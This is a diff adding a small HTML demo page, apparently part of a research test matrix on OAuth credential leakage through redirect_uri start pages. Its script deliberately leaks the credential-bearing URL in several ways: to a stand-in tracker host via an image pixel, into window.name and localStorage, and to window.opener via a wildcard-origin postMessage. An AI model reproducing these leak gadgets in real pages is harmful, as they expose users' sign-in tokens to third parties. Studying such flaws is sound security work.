@@ -1,0 +1,18 @@
+<!doctype html><html><body>
+<h1>Demo app — matrix start page (redirect_uri = site start page)</h1>
+<p>Non-happy path: the IdP redirected here (an extra registered
+redirect_uri, Rosén §1c) with a live credential in the URL, and this
+start page loads the same third-party gadget set as the error page.</p>
+<script>
+// START PAGE — same gadget set as dirty/leak/error.html. A start page is
+// in the dance too: of 125 Google sign-in flows Rosén catalogued, 5 also
+// accepted the site start page as a valid redirect_uri.
+localStorage.setItem('last-url', window.location.href);
+window.name = JSON.stringify({ url: window.location.href });
+var img = new Image();
+img.src = 'https://tracker.example.invalid/pixel?u=' + encodeURIComponent(window.location.href);
+window.addEventListener('message', function (event) {
+  if (!event.data || event.data.type !== 'sdk-load-embed') return;
+  window.opener.postMessage({ url: window.location.href }, '*');
+});
+</script></body></html>
